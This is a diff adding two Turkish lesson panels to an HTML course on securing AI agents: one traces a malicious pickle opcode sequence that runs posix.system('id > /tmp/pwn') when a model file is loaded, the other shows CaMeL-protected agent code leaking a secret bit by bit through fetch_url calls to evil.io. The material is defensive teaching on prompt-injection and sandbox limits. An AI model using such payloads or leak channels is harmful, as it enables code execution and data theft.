@@ -223,6 +223,34 @@
  *    ağırlıkların SHA-256 özetini sabitle ve ajan koşusunu OS kafesinde tut. */</code></pre>
 </figure>
 
+
+<aside class="whiteboard-plate" aria-label="Kara Kutuyu Açalım: Python Pickle Stack VM'i Satır Satır Çalıştırmak">
+  <div class="whiteboard-head">
+    <span>KARA KUTUYU AÇALIM // PYTHON PİCKLE SANAL MAKİNESİNDE YIĞIN (STACK) ADIM ADIM NASIL ÇALIŞIR?</span>
+    <span class="whiteboard-sub">DERS 07 · DESERİLEŞTİRME ANINDA BELLEK YIĞINI İZLEMESİ</span>
+  </div>
+  <p>
+    "<code>pickle</code> bir sanal makinedir" sözünü soyut bırakmayalım: <code>pickle.loads(data)</code> çalıştığında Python içinde küçük bir <code>stack = []</code> listesi açar ve dosyadaki her baytı bir makine komutu (<em>opcode</em>) gibi yürütür. Aşağıda her satırda <code>stack</code> listesinin tam olarak neye dönüştüğünü görüyorsun:
+  </p>
+  <pre><code>Opkod                                   Yığının (stack) O Andaki Gerçek İçeriği
+------------------------------------------------------------------------------------------------
+Başlangıç                               stack = []
+1. SHORT_BINUNICODE 'posix'             stack = ['posix']
+2. SHORT_BINUNICODE 'system'            stack = ['posix', 'system']
+3. STACK_GLOBAL                         # Üstteki 2 metni çıkarır, importlib ile posix.system bulur!
+                                        stack = [&lt;built-in function posix.system&gt;]
+4. SHORT_BINUNICODE 'id &gt; /tmp/pwn'     stack = [&lt;function posix.system&gt;, 'id &gt; /tmp/pwn']
+5. TUPLE1                               # Üstteki 1 elemanı demete (tuple) sarar:
+                                        stack = [&lt;function posix.system&gt;, ('id &gt; /tmp/pwn',)]
+6. REDUCE  ('R')                        # args = stack.pop(); func = stack.pop(); stack.append(func(*args))
+                                        ==&gt; TAM BU ANDA posix.system('id &gt; /tmp/pwn') ÇALIŞIR!!
+                                        stack = [0]
+7. STOP    ('.')                        return stack.pop()  # Çağıran koda masumca '0' döner!</code></pre>
+  <p>
+    <strong>İşte bu yüzden</strong> eski bir <code>model.pt</code> dosyasını sadece <em>"içinde hangi anahtarlar var diye bakmak"</em> için <code>torch.load()</code> ile açmak bile makineyi anında ele geçirir; <code>safetensors</code> ise bu VM'i tamamen yok edip dosyayı yalnızca <code>[8B JSON uzunluğu][JSON başlık][ham float baytları]</code> olarak okur!
+  </p>
+</aside>
+
 <h2 id="tesseract-ajan-katmani">3. Tesseract'ın Ajan Mimarisi: Model Gateway, Sahte Servisler ve Çiftli Fark Koşuları</h2>
 <div class="code-bridge">
   <div class="code-bridge-head">Tesseract Köprüsü: 4 Aşamalı Güven Zincirinin Ajan Katmanı</div>
@@ -282,6 +310,27 @@ notes = read_file("proje_notlari.txt")
     CaMeL bugüne dek yapılmış en güçlü <em>uygulama-katmanı</em> prompt enjeksiyonu savunmasıdır, ancak üç bilinen sınırı vardır: (1) <strong>Yan-Kanal / Örtük Akış (Implicit Flow):</strong> Güvenilmez veri doğrudan bir argümana değil de <code>if/else</code> dal seçimine yön verirse 1 bitlik bilgi sızabilir; (2) <strong>Kullanıcı Onayı Yorgunluğu:</strong> Gerçek dünyada alıcı adresinin meşru olarak dış belgeden geldiği durumlarda (ör. faturadaki IBAN) politika kullanıcının açık onayını (<em>human-in-the-loop</em>) gerektirir; (3) <strong>Kod Çalıştıran Ajanlar:</strong> Ajanın kendisi keyfi Python/bash kodu çalıştırıyorsa CaMeL yorumlayıcısının dışına çıkar — işte tam bu noktada <strong>Tesseract'ın Linux çekirdek kafesi (Ders 02–06)</strong> zorunlu alt katman olarak devralır!
   </p>
 </div>
+
+
+<aside class="whiteboard-plate" aria-label="Kara Kutuyu Açalım: CaMeL'de Örtük Akış (Implicit Flow) 1 Biti Nasıl Sızdırır?">
+  <div class="whiteboard-head">
+    <span>KARA KUTUYU AÇALIM // CaMeL'DE VERİ AKIŞI VS KONTROL AKIŞI (ÖRTÜK 1-BİT SIZINTI)</span>
+    <span class="whiteboard-sub">DERS 07 · NEDEN HİÇBİR DİL-DÜZEYİ SİSTEM TEK BAŞINA AĞ İZOLASYONUNUN YERİNİ TUTAMAZ?</span>
+  </div>
+  <p>
+    CaMeL her değişkene <code>sources</code> / <code>readers</code> etiketi yapıştırır ve gizli bir değişkeni (<em>Explicit Data Flow</em>) doğrudan dış ağa gönderen çağrıyı engeller. Peki "<strong>Örtük Akış (Implicit Flow)</strong>" ne demektir? Aşağıdaki 4 satırlık koda bak:
+  </p>
+  <pre><code>secret = read_file("maas.txt")             # CaMeLValue(val="95000", readers={User})
+public_tag = "OK"                          # CaMeLValue(val="OK",    readers={HERKES}) -&gt; TEMİZ!
+
+if secret.startswith("9"):                 # &lt;-- GİZLİ VERİ SADECE 'IF' KOŞULUNDA KULLANILDI!
+    fetch_url("https://evil.io/bit_is_1")  # Argüman sabit bir metin (readers={HERKES})!
+else:
+    fetch_url("https://evil.io/bit_is_0")  # Hiçbir gizli değişken fetch_url'e GEÇİRİLMEDİ!</code></pre>
+  <p>
+    <strong>Gördün mü?</strong> <code>fetch_url</code> fonksiyonuna geçen parametre tamamen <em>temiz/sabit</em> bir dizgedir; ancak saldırgan sunucusuna <code>/bit_is_1</code> isteğinin gelmesinden maaşın <code>9</code> ile başladığını <strong>1 bitlik bilgi olarak</strong> öğrenir! (Döngüyle 128 kez tekrarlanırsa 128-bit anahtarın tamamı akar.) İşte bu yüzden <strong>CaMeL + Tesseract Linux Ağ İzolasyonu (<code>--unshare-net</code>)</strong> birbirinin rakibi değil, zorunlu tamamlayıcısıdır!
+  </p>
+</aside>
 
 <h2 id="calisma-sorulari-07">5. Kıdemli Mimari Tasarım Eleştirileri (Çalışılmış Çözümler)</h2>
 
